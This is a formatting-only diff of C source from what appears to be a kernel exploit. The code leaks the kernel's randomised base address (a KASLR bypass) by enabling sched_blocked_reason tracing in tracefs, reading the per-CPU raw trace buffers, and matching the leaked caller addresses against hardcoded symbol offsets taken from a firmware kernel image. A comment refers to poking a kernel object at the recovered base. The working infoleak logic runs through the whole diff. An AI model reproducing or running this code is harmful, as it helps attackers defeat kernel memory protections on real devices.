@@ -6,13 +6,13 @@
 
 #define SLIDE_TRACEFS_ROOT "/sys/kernel/tracing"
 
-#define SLIDE_SAMPLE_USEC   250000
-#define SLIDE_BUFFER_KB     "4096"
+#define SLIDE_SAMPLE_USEC 250000
+#define SLIDE_BUFFER_KB "4096"
 
 struct slide_sym {
   const char *name;
-  uint64_t link_off;   /* symbol offset from KIMAGE_TEXT_BASE */
-  uint32_t size;       /* symbol size, validates the table at runtime */
+  uint64_t link_off; /* symbol offset from KIMAGE_TEXT_BASE */
+  uint32_t size;     /* symbol size, validates the table at runtime */
 };
 
 /* Verified against firmware/kernel_decomp.bin + kallsyms.txt:
@@ -20,17 +20,17 @@ struct slide_sym {
  *   rcu_gp_kthread  0x1e2974, next symbol 0x1e441c → size 0x1aa8
  * Both sizes were also echoed by the live trace text. */
 static const struct slide_sym slide_syms[] = {
-  {"worker_thread", 0x00102910ULL, 0x960},
-  {"rcu_gp_kthread", 0x001e2974ULL, 0x1aa8},
+    {"worker_thread", 0x00102910ULL, 0x960},
+    {"rcu_gp_kthread", 0x001e2974ULL, 0x1aa8},
 };
 #define SLIDE_NSYMS (sizeof(slide_syms) / sizeof(slide_syms[0]))
 
-#define SLIDE_MAX_SITES   32
+#define SLIDE_MAX_SITES 32
 #define SLIDE_MAX_CALLERS 24
 
 struct slide_site {
   int sym;
-  uint64_t site_off;  /* link offset of the reported wchan */
+  uint64_t site_off; /* link offset of the reported wchan */
   int count;
 };
 
@@ -80,8 +80,8 @@ static long slide_parse_hex(const char **pp) {
 /* One text line, e.g.
  *   ... sched_blocked_reason: pid=505 iowait=0 caller=worker_thread+0x590/0x960
  *       [] delay=123 */
-static void slide_parse_line(const char *line, struct slide_site *sites,
-                             int max_sites, int *nsites) {
+static void slide_parse_line(const char *line, struct slide_site *sites, int max_sites,
+                             int *nsites) {
   const char *p = strstr(line, "caller=");
   if (!p) {
     return;
@@ -226,8 +226,7 @@ static int slide_collect_callers(struct slide_caller *out, int max) {
   (void)max;
   for (int cpu = 0; cpu < cpu_count; cpu++) {
     char path[128];
-    snprintf(path, sizeof(path),
-             SLIDE_TRACEFS_ROOT "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+    snprintf(path, sizeof(path), SLIDE_TRACEFS_ROOT "/per_cpu/cpu%d/trace_pipe_raw", cpu);
     int fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
     if (fd < 0) {
       continue;
@@ -253,9 +252,8 @@ static int slide_apply(uintptr_t base, const char *source) {
    * image object we poke is addressed as kaslr_base + link offset. */
   slide_p0_offset = 0;
   kaslr_done = 1;
-  pr_success("slide-kaslr-ok source=%s pid=%d base=%016llx slide=%016llx\n",
-             source, getpid(), (unsigned long long)kaslr_base,
-             (unsigned long long)kaslr_slide);
+  pr_success("slide-kaslr-ok source=%s pid=%d base=%016llx slide=%016llx\n", source,
+             getpid(), (unsigned long long)kaslr_base, (unsigned long long)kaslr_slide);
   return 1;
 }
 
@@ -287,8 +285,7 @@ static int slide_leak_from_tracefs(void) {
     }
   }
   slide_tracefs_write(buffer_kb, SLIDE_BUFFER_KB);
-  if (!slide_tracefs_write(tracing_on, "0") ||
-      !slide_tracefs_write(event_enable, "1") ||
+  if (!slide_tracefs_write(tracing_on, "0") || !slide_tracefs_write(event_enable, "1") ||
       !slide_tracefs_write(tracing_on, "1")) {
     pr_warning("slide tracefs setup failed errno=%d\n", errno);
     return 0;
@@ -314,15 +311,13 @@ static int slide_leak_from_tracefs(void) {
 
   pr_info("slide: %d site(s), %d caller(s)\n", nsites, ncallers);
   for (int i = 0; i < nsites; i++) {
-    pr_info("slide site[%d] %s+%#llx count=%d\n", i,
-            slide_syms[sites[i].sym].name,
-            (unsigned long long)(sites[i].site_off -
-                                 slide_syms[sites[i].sym].link_off),
+    pr_info("slide site[%d] %s+%#llx count=%d\n", i, slide_syms[sites[i].sym].name,
+            (unsigned long long)(sites[i].site_off - slide_syms[sites[i].sym].link_off),
             sites[i].count);
   }
   for (int i = 0; i < ncallers; i++) {
-    pr_info("slide caller[%d] %016llx count=%d\n", i,
-            (unsigned long long)callers[i].addr, callers[i].count);
+    pr_info("slide caller[%d] %016llx count=%d\n", i, (unsigned long long)callers[i].addr,
+            callers[i].count);
   }
 
   if (!nsites || !ncallers) {
@@ -370,8 +365,8 @@ static int slide_leak_from_tracefs(void) {
     }
   }
 
-  pr_info("slide: best base=%016llx votes=%d support=%d\n",
-          (unsigned long long)best_base, best_votes, best_support);
+  pr_info("slide: best base=%016llx votes=%d support=%d\n", (unsigned long long)best_base,
+          best_votes, best_support);
   if (!best_base || best_votes < 3) {
     pr_warning("slide: no confident base\n");
     return 0;
